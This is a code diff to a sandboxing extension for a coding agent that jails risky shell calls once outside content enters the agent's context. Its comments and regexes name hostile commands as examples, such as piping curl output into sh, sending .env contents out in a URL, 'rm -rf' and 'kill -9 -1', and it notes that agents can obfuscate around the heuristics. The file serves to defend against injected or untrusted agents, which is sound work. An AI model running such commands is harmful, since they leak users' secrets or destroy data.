@@ -20,8 +20,8 @@
  * a web search costs nothing. Matters most with abliterated weights, which will not argue back.
  *
  * Default (taint_gate=contain): no prompts. A risky bash call runs in a strict bwrap jail instead (whole host read-only,
- * private /tmp, no network, cleared env, secrets hidden), a subagent starts tainted, and a risky read/edit/write is denied
- * with a reason. Without bwrap it asks as above. taint_gate=ask (TAINT_GATE_MODE, /taint-gate, ./harness config) always asks.
+ * private /tmp, no network, cleared env, own PID namespace, secrets hidden), a subagent starts tainted, and a risky
+ * read/edit/write is denied with a reason. Every tainted jail also drops environment variables named like a key or token. Without bwrap it asks as above. taint_gate=ask (TAINT_GATE_MODE, /taint-gate, ./harness config) always asks.
  * Off switch: taint_gate=off (TAINT_GATE_MODE, /taint-gate, ./harness config) or TAINT_GATE_DISABLED=1.
  */
 import { spawnSync } from "node:child_process";
@@ -31,7 +31,7 @@ import * as path from "node:path";
 import { fileURLToPath } from "node:url";
 import * as piAgent from "@earendil-works/pi-coding-agent";
 import type { ExtensionAPI } from "@earendil-works/pi-coding-agent";
-import { isOutsideContent, subagentSawOutside, ev, isLocalOnlyFetch, setBashWrap, markTainted, quotedAt, setGateOff } from "./harness-profile/index.ts";
+import { isOutsideContent, subagentSawOutside, ev, isLocalOnlyFetch, setBashWrap, markTainted, quotedAt, heredocSplit, setGateOff } from "./harness-profile/index.ts";
 
 
 // shortcut: regex heuristics on the command string. A determined agent can obfuscate around them
@@ -40,9 +40,14 @@ import { isOutsideContent, subagentSawOutside, ev, isLocalOnlyFetch, setBashWrap
 // unless the command runs a string (sh -c, eval, xargs, python -c), where the quotes are the program. The "what it touches"
 // rules keep the raw command: a quoted path is still a path (`rm -rf "~"`).
 // $( ) and backticks run inside double quotes too: echo "$(curl … | sh)" is a pipe into a shell, not data
+// shortcut: a secret is told by its name; one under another name (DATABASE_URL with a password) gets through
+const SECRET_NAME = "KEY|TOKEN|SECRET|PASSW|CREDENTIAL";
+const SECRET_ENV = new RegExp(SECRET_NAME, "i");
+const SECRET_VAR = new RegExp(`\\$\\{?\\w*(?:${SECRET_NAME})`, "i");
 const runsString = /\b(ba|z|da)?sh\s+-\w*c\b|\beval\b|\bxargs\b|\b(python3?|node|perl|ruby|php)\s+-[cer]\b|\$\(|`/;
 // one pass with escapes and comments: the apostrophe in `# don't` or `don\'t` opens no string that would swallow a later `| sh`
-const emptyQuotes = (s: string) =>
+const emptyQuotes = (s: string) => heredocSplit(s).map(emptyQuotesIn).join("");
+const emptyQuotesIn = (s: string) =>
 	s.replace(/\\.|'[^']*'|"(?:[^"\\]|\\.)*"|(?<=^|[\s;&|(])#[^\n]*/g, (m) => (m[0] === "\\" ? m : m[0] === "#" ? "" : '""'));
 const SEND: [RegExp, string][] = [
 	[/\bcurl\b[^|;&\n]*(\s-[a-zA-Z]*[dFT]\b|\s-X\s*(POST|PUT|PATCH|DELETE)\b|--data|--form|--upload-file|--json|--request\s*(POST|PUT|PATCH|DELETE)\b)/, "uploads data with curl"],
@@ -73,7 +78,7 @@ const FETCH_SUBST = /\b(?:curl|wget)\b(?:[^|;&\n()"'`$\\]|\\[\s\S]|\$(?!\()|'[^'
  *  (D=$(cat .env); curl https://x/?d=$D). It looks like a plain GET, so the upload flags in SEND never see it. */
 const sendsInAddress = (cmd: string) => {
 	if (!/\b(curl|wget)\b/.test(cmd) || isLocalOnlyFetch(cmd)) return false;
-	if (DOTENV.test(cmd)) return true;
+	if (DOTENV.test(cmd) || SECRET_VAR.test(cmd)) return true;
 	// a backtick after an odd number of them closes V=`curl …`, which only reads
 	return [...cmd.matchAll(FETCH_SUBST)].some((m) => m[1] === "$(" || (cmd.slice(0, m.index).split("`").length - 1) % 2 === 0);
 };
@@ -230,7 +235,8 @@ export function wrapBwrap(
 		args.push("--tmpfs", "/tmp", "--tmpfs", "/run");
 		if (tmp && tmp !== "/tmp" && exists(tmp)) args.push("--tmpfs", tmp);
 		for (const d of dirs) args.push("--ro-bind", d, d); // back on top of the tmpfs when the project lives in /tmp
-		args.push("--unshare-net", "--clearenv");
+		// its own PIDs: `kill -9 -1` in the jail must not reach the user's session, the engine or pi
+		args.push("--unshare-net", "--unshare-pid", "--clearenv");
 		for (const k of KEEP_ENV) if (process.env[k] !== undefined) args.push("--setenv", k, process.env[k]!);
 	} else {
 		if (opts.tainted) {
@@ -251,6 +257,8 @@ export function wrapBwrap(
 	}
 	if (opts.tainted || opts.strict) {
 		if (!opts.relaxed && !opts.strict) args.push("--unshare-net");
+		// API keys and tokens live in env vars, and relaxed keeps the network (strict cleared them all above)
+		if (!opts.strict) for (const k of Object.keys(process.env)) if (SECRET_ENV.test(k)) args.push("--unsetenv", k);
 		for (const rel of SECRET_DIRS) {
 			const p = path.join(home, rel);
 			if (exists(p)) args.push("--tmpfs", real(p));
@@ -296,6 +304,9 @@ export const parseGateMode = (raw: unknown): GateMode => {
 	if (v === "off" || v === "0" || v === "false") return "off";
 	return "contain";
 };
+
+// pi drops what a command handler returns: it has to be shown
+const say = (ctx: any, text: string, level: "info" | "warning" = "info") => ctx?.ui?.notify?.(text, level);
 
 const JAIL_NOTE =
 	"[taint-gate: outside content is in context, so this command ran in a strict sandbox: read-only files, private /tmp, no network, " +
@@ -432,38 +443,38 @@ export default function taintGate(pi: ExtensionAPI) {
 
 	pi.registerCommand("sandbox", {
 		description: "taint-gate bwrap sandbox mode: relaxed (default) | tainted | always | off",
-		handler: async (args: string) => {
+		handler: async (args: string, ctx: any) => {
 			const a = String(args ?? "").trim().toLowerCase();
 			if (a === "relaxed" || a === "tainted" || a === "always" || a === "off") sandboxOverride = a;
-			else if (a) return `unknown mode "${a}" — use: relaxed | tainted | always | off`;
-			return `sandbox: ${sandboxMode()}${!hasBwrap() ? " (bwrap unavailable)" : ""} (./harness config -> sandbox or TAINT_GATE_SANDBOX makes it permanent)`;
+			else if (a) return say(ctx, `unknown mode "${a}" — use: relaxed | tainted | always | off`, "warning");
+			say(ctx, `sandbox: ${sandboxMode()}${!hasBwrap() ? " (bwrap unavailable)" : ""} (./harness config -> sandbox or TAINT_GATE_SANDBOX makes it permanent)`);
 		},
 	});
 
 	pi.registerCommand("taint-gate", {
 		description: "risky calls after outside content: contain (default, jail them, no prompts) | ask (prompt for each) | off (disable)",
-		handler: async (args: string) => {
+		handler: async (args: string, ctx: any) => {
 			const a = String(args ?? "").trim().toLowerCase();
 			if (a === "ask" || a === "contain" || a === "off") {
 				gateOverride = a;
 				setGateOff(a === "off");
 				if (a === "off") { setTainted(null); approvedCalls.clear(); }
-			} else if (a) return `unknown mode "${a}" — use: contain | ask | off`;
+			} else if (a) return say(ctx, `unknown mode "${a}" — use: contain | ask | off`, "warning");
 			const whyAsk = gateMode() === "contain" && sandboxMode() === "off"
 				? (!hasBwrap() ? " (no bwrap, so it asks)" : " (sandbox off, so it asks)")
 				: "";
-			return `taint-gate: ${gateMode()} | sandbox: ${sandboxMode()}${whyAsk} (./harness config -> taint-gate or TAINT_GATE_MODE makes it permanent)`;
+			say(ctx, `taint-gate: ${gateMode()} | sandbox: ${sandboxMode()}${whyAsk} (./harness config -> taint-gate or TAINT_GATE_MODE makes it permanent)`);
 		},
 	});
 
 	pi.registerCommand("taint-stats", {
 		description: "taint-gate: is the session tainted, and how many risky calls were asked / allowed / blocked",
-		handler: async () => {
+		handler: async (_args: string, ctx: any) => {
 			const m = sandboxMode();
 			const sb = m === "off" ? "off"
 				: tainted ? (m === "relaxed" ? "bwrap (relaxed, net+gpu on, secrets hidden)" : `bwrap (${m}, net off, secrets hidden)`)
 				: m === "always" ? "bwrap (always, ro-root)" : `bwrap (${m}, idle)`;
-			return `tainted: ${tainted ?? "no"} | risky calls asked: ${asked} (allowed ${allowed}, blocked ${blocked}), contained without asking: ${contained} | gate: ${gateMode()} | sandbox: ${sb}`;
+			say(ctx, `tainted: ${tainted ?? "no"} | risky calls asked: ${asked} (allowed ${allowed}, blocked ${blocked}), contained without asking: ${contained} | gate: ${gateMode()} | sandbox: ${sb}`);
 		},
 	});
 }
